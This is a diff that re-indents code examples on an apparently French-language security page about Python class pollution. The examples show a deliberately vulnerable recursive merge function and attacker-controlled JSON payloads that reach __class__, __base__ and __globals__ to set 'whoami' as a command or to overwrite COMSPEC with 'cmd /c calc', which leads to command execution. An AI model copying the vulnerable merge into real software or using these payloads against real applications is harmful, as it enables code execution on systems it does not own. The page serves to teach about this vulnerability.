@@ -39,25 +39,25 @@ print(vars(emp)) #{}
 
 # Vulenrable function
 def merge(src, dst):
-# Recursive merge function
-for k, v in src.items():
-if hasattr(dst, '__getitem__'):
-if dst.get(k) and type(v) == dict:
-merge(v, dst.get(k))
-else:
-dst[k] = v
-elif hasattr(dst, k) and type(v) == dict:
-merge(v, getattr(dst, k))
-else:
-setattr(dst, k, v)
+    # Recursive merge function
+    for k, v in src.items():
+        if hasattr(dst, '__getitem__'):
+            if dst.get(k) and type(v) == dict:
+                merge(v, dst.get(k))
+            else:
+                dst[k] = v
+        elif hasattr(dst, k) and type(v) == dict:
+            merge(v, getattr(dst, k))
+        else:
+            setattr(dst, k, v)
 
 
 USER_INPUT = {
-"name":"Ahemd",
-"age": 23,
-"manager":{
-"name":"Sarah"
-}
+    "name":"Ahemd",
+    "age": 23,
+    "manager":{
+        "name":"Sarah"
+    }
 }
 
 merge(USER_INPUT, emp)
@@ -77,31 +77,31 @@ class HR(Employee): pass # Class inherits from Employee class
 class Recruiter(HR): pass # Class inherits from HR class
 
 class SystemAdmin(Employee): # Class inherits from Employee class
-def execute_command(self):
-command = self.custom_command if hasattr(self, 'custom_command') else 'echo Hello there'
-return f'[!] Executing: "{command}", output: "{popen(command).read().strip()}"'
+    def execute_command(self):
+        command = self.custom_command if hasattr(self, 'custom_command') else 'echo Hello there'
+        return f'[!] Executing: "{command}", output: "{popen(command).read().strip()}"'
 
 def merge(src, dst):
-# Recursive merge function
-for k, v in src.items():
-if hasattr(dst, '__getitem__'):
-if dst.get(k) and type(v) == dict:
-merge(v, dst.get(k))
-else:
-dst[k] = v
-elif hasattr(dst, k) and type(v) == dict:
-merge(v, getattr(dst, k))
-else:
-setattr(dst, k, v)
+    # Recursive merge function
+    for k, v in src.items():
+        if hasattr(dst, '__getitem__'):
+            if dst.get(k) and type(v) == dict:
+                merge(v, dst.get(k))
+            else:
+                dst[k] = v
+        elif hasattr(dst, k) and type(v) == dict:
+            merge(v, getattr(dst, k))
+        else:
+            setattr(dst, k, v)
 
 USER_INPUT = {
-"__class__":{
-"__base__":{
-"__base__":{
-"custom_command": "whoami"
-}
-}
-}
+    "__class__":{
+        "__base__":{
+            "__base__":{
+                "custom_command": "whoami"
+            }
+        }
+    }
 }
 
 recruiter_emp = Recruiter()
@@ -125,21 +125,21 @@ print(system_admin_emp.execute_command())
 Le mapping `__globals__` d'une fonction expose l'espace de noms du module accessible depuis une méthode définie dans ce module.<sup>[[1]](#references)[[4]](#references)</sup>
 ```python
 def merge(src, dst):
-# Recursive merge function
-for k, v in src.items():
-if hasattr(dst, '__getitem__'):
-if dst.get(k) and type(v) == dict:
-merge(v, dst.get(k))
-else:
-dst[k] = v
-elif hasattr(dst, k) and type(v) == dict:
-merge(v, getattr(dst, k))
-else:
-setattr(dst, k, v)
+    # Recursive merge function
+    for k, v in src.items():
+        if hasattr(dst, '__getitem__'):
+            if dst.get(k) and type(v) == dict:
+                merge(v, dst.get(k))
+            else:
+                dst[k] = v
+        elif hasattr(dst, k) and type(v) == dict:
+            merge(v, getattr(dst, k))
+        else:
+            setattr(dst, k, v)
 
 class User:
-def __init__(self):
-pass
+    def __init__(self):
+        pass
 
 class NotAccessibleClass: pass
 
@@ -161,21 +161,21 @@ Sous Windows, `Popen(..., shell=True)` utilise la variable d’environnement `CO
 import subprocess, json
 
 class Employee:
-def __init__(self):
-pass
+    def __init__(self):
+        pass
 
 def merge(src, dst):
-# Recursive merge function
-for k, v in src.items():
-if hasattr(dst, '__getitem__'):
-if dst.get(k) and type(v) == dict:
-merge(v, dst.get(k))
-else:
-dst[k] = v
-elif hasattr(dst, k) and type(v) == dict:
-merge(v, getattr(dst, k))
-else:
-setattr(dst, k, v)
+    # Recursive merge function
+    for k, v in src.items():
+        if hasattr(dst, '__getitem__'):
+            if dst.get(k) and type(v) == dict:
+                merge(v, dst.get(k))
+            else:
+                dst[k] = v
+        elif hasattr(dst, k) and type(v) == dict:
+            merge(v, getattr(dst, k))
+        else:
+            setattr(dst, k, v)
 
 # Overwrite env var "COMSPEC" to execute a calc
 USER_INPUT = json.loads('{"__init__":{"__globals__":{"subprocess":{"os":{"environ":{"COMSPEC":"cmd /c calc"}}}}}}') # attacker-controlled value
@@ -196,25 +196,25 @@ from os import system
 import json
 
 def merge(src, dst):
-# Recursive merge function
-for k, v in src.items():
-if hasattr(dst, '__getitem__'):
-if dst.get(k) and type(v) == dict:
-merge(v, dst.get(k))
-else:
-dst[k] = v
-elif hasattr(dst, k) and type(v) == dict:
-merge(v, getattr(dst, k))
-else:
-setattr(dst, k, v)
+    # Recursive merge function
+    for k, v in src.items():
+        if hasattr(dst, '__getitem__'):
+            if dst.get(k) and type(v) == dict:
+                merge(v, dst.get(k))
+            else:
+                dst[k] = v
+        elif hasattr(dst, k) and type(v) == dict:
+            merge(v, getattr(dst, k))
+        else:
+            setattr(dst, k, v)
 
 class Employee:
-def __init__(self):
-pass
+    def __init__(self):
+        pass
 
 def execute(*, command='whoami'):
-print(f'Executing {command}')
-system(command)
+    print(f'Executing {command}')
+    system(command)
 
 print(execute.__kwdefaults__) #> {'command': 'whoami'}
 execute() #> Executing whoami
